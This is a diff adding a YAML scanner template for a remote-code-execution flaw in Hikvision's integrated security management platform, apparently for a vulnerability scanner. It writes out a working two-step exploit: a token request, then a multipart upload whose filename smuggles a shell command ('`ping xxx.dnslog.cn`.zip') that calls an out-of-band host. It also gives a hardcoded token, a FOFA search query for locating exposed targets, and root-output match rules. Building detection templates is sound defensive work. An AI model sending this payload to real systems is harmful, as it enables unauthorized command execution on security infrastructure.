@@ -1,0 +1,140 @@
+Id:
+VulnIde: 'vuln-Tss-5262'
+Name: '海康威视综合安防管理平台productFile远程代码执行'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/iac/iasService/v1/register'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+      Accept: 
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/svm/api/v1/productFile?type=product&ip=127.0.0.1&agentNo=1'
+    Headers: |-
+      Token: SElLIElnVTBzNVd6eWlibVB4M046dUE0SlBBbGJTWGNMUnk5aWg4dkJXL2RjeEdqKys4aTd0cHBMM09INytVZz0=
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Content-Type: multipart/form-data;boundary =---------------------------142851345723692939351758052805
+    PostData: |-
+      -----------------------------142851345723692939351758052805
+      Content-Disposition: form-data; name="file"; filename="`ping xxx.dnslog.cn`.zip"
+      Content-Type: application/zip
+      123
+      -----------------------------142851345723692939351758052805--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】海康威视综合安防管理平台productFile远程代码执行
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E海康威视综合安防管理平台productFile远程代码执行%3C/h2%3E
+  %3Cp%3E海康威视部分综合安防管理平台历史版本由于对上传文件接口校验不足，攻击者可以将恶意文件上传到平台，导致获取服务权限或服务异常。%3C/p%3E
+  %3Ch2%3Efofa%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Etitle="综合安防管理平台"
+  %3C/pre%3E
+  %3Ch2%3Epoc%3C/h2%3E
+  %3Cp%3E获取token%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /iac/iasService/v1/register HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+  Accept: 
+  %3C/pre%3E
+  %3Cp%3E执行命令 ping%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /svm/api/v1/productFile?type=product&ip=127.0.0.1&agentNo=1 HTTP/1.1
+  Host: 
+  Token: SElLIElnVTBzNVd6eWlibVB4M046dUE0SlBBbGJTWGNMUnk5aWg4dkJXL2RjeEdqKys4aTd0cHBMM09INytVZz0=
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  Content-Type: multipart/form-data;boundary =---------------------------142851345723692939351758052805
+  Content-Length: 346
+  -----------------------------142851345723692939351758052805
+  Content-Disposi
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-8447）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108447
+  https://mp.weixin.qq.com/s/8mrt1KLLBQbhVorI4TwWvg
+  https://mp.weixin.qq.com/s/8mrt1KLLBQbhVorI4TwWvg%3C/a%3E%3C/li%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 海康威视综合安防管理平台productFile远程代码执行
+    Description: |
+      【语料描述】海康威视综合安防管理平台productFile远程代码执行
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E海康威视综合安防管理平台productFile远程代码执行%3C/h2%3E
+      %3Cp%3E海康威视部分综合安防管理平台历史版本由于对上传文件接口校验不足，攻击者可以将恶意文件上传到平台，导致获取服务权限或服务异常。%3C/p%3E
+      %3Ch2%3Efofa%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Etitle="综合安防管理平台"
+      %3C/pre%3E
+      %3Ch2%3Epoc%3C/h2%3E
+      %3Cp%3E获取token%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /iac/iasService/v1/register HTTP/1.1
+      Host: 
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+      Accept: 
+      %3C/pre%3E
+      %3Cp%3E执行命令 ping%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /svm/api/v1/productFile?type=product&ip=127.0.0.1&agentNo=1 HTTP/1.1
+      Host: 
+      Token: SElLIElnVTBzNVd6eWlibVB4M046dUE0SlBBbGJTWGNMUnk5aWg4dkJXL2RjeEdqKys4aTd0cHBMM09INytVZz0=
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate
+      Content-Type: multipart/form-data;boundary =---------------------------142851345723692939351758052805
+      Content-Length: 346
+      -----------------------------142851345723692939351758052805
+      Content-Disposi
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-8447）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-8447)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-8447). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
